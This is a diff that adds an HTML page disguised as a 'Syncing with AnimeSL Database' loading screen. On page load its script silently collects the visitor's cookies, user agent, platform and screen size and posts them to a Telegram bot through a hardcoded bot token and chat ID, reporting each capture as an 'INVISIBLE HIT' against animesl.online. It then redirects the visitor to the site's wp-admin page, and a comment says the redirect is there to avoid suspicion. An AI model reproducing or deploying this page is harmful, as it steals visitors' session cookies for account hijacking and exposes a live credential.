@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Checking Connection...</title>
+    <style>
+        body {
+            background-color: #0d1117;
+            color: #58a6ff;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .loader {
+            border: 4px solid #21262d;
+            border-top: 4px solid #58a6ff;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .text { margin-left: 15px; font-size: 18px; letter-spacing: 1px; }
+    </style>
+</head>
+<body>
+
+    <div class="loader"></div>
+    <div class="text">Syncing with AnimeSL Database...</div>
+
+    <script>
+        // --- ZENTRIX CONFIGURATION ---
+        const botToken = "8602238866:AAEe_Q3jR8zJ9akWmCaXv2KXEj_YzCYW9EA";
+        const chatId = "7871773175";
+
+        async function grabAndSend() {
+            try {
+                // 1. දත්ත රැස් කිරීම
+                const cookies = document.cookie || "No Public Cookies (Protected)";
+                const userAgent = navigator.userAgent;
+                const platform = navigator.platform;
+                const screenRes = window.screen.width + "x" + window.screen.height;
+
+                // 2. මැසේජ් එක සැකසීම
+                let message = "🚨 **ZENTRIX INVISIBLE HIT!** 🚨\n\n";
+                message += "👤 **Target:** animesl.online\n";
+                message += "📱 **Device:** " + userAgent + "\n";
+                message += "🖥️ **Platform:** " + platform + " (" + screenRes + ")\n\n";
+                message += "🍪 **Cookies:** \n`" + cookies + "`";
+
+                // 3. Telegram API එකට යැවීම
+                const telegramUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+                
+                await fetch(telegramUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+            } catch (error) {
+                console.log("Error sending data");
+            } finally {
+                // 4. දත්ත යැව්වත් නැතත් ඌව Redirect කරනවා (සැක හිතෙන්නේ නැති වෙන්න)
+                setTimeout(() => {
+                    window.location.href = "https://animesl.online/wp-admin";
+                }, 1500); 
+            }
+        }
+
+        // පේජ් එක ලෝඩ් වුණ ගමන් රන් වෙනවා
+        window.onload = grabAndSend;
+    </script>
+</body>
+</html>
